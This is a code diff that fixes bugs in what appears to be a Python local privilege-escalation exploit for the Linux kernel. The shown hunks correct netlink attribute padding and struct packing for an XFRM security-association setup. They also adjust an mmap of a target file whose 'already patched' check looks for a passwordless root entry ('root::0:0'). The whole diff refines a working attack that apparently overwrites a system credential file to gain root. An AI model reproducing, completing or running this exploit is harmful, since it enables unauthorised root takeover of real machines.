@@ -281,8 +281,9 @@ def _nl_attr(buf, off, atype, data):
     rta_aligned = (rta_len + 3) & ~3
     struct.pack_into('<HH', buf, off, rta_len, atype)
     buf[off+4:off+4+dl] = data
-    for i in range(dl, rta_aligned - 4):
-        buf[off+4+i] = 0
+    pad = rta_aligned - 4 - dl
+    if pad > 0:
+        buf[off+4+dl:off+4+dl+pad] = b'\x00' * pad
     return off + rta_aligned
 
 def _add_xfrm_sa(spi, seqhi):
@@ -330,11 +331,11 @@ def _add_xfrm_sa(spi, seqhi):
 
     enc = bytearray(16)
     struct.pack_into('<H', enc, 0, UDP_ENCAP_ESPINUDP)
-    struct.pack_into('>HH', enc, 2, ENC_PORT)
+    struct.pack_into('>HH', enc, 2, ENC_PORT, ENC_PORT)
     a = _nl_attr(buf, a, XFRMA_ENCAP, bytes(enc))
 
     esn = bytearray(28)
-    struct.pack_into('<IIIIIII', esn, 0, 1, 0, REPLAY_SEQ, 0, seqhi, 32)
+    struct.pack_into('<IIIIIII', esn, 0, 1, 0, REPLAY_SEQ, 0, seqhi, 32, 0)
     a = _nl_attr(buf, a, XFRMA_REPLAY_ESN_VAL, bytes(esn))
 
     struct.pack_into('<I', buf, 0, a)
@@ -634,7 +635,8 @@ def rxrpc_lpe_main():
         WARN("target too small")
         return False
 
-    mm = mmap.mmap(rfd, 4096, mmap.MAP_SHARED, mmap.PROT_READ)
+    fsz = os.fstat(rfd).st_size
+    mm = mmap.mmap(rfd, min(fsz, 4096), mmap.MAP_SHARED, mmap.PROT_READ)
     if mm[:9] == b"root::0:0":
         LOG("already patched")
         mm.close(); os.close(rfd)
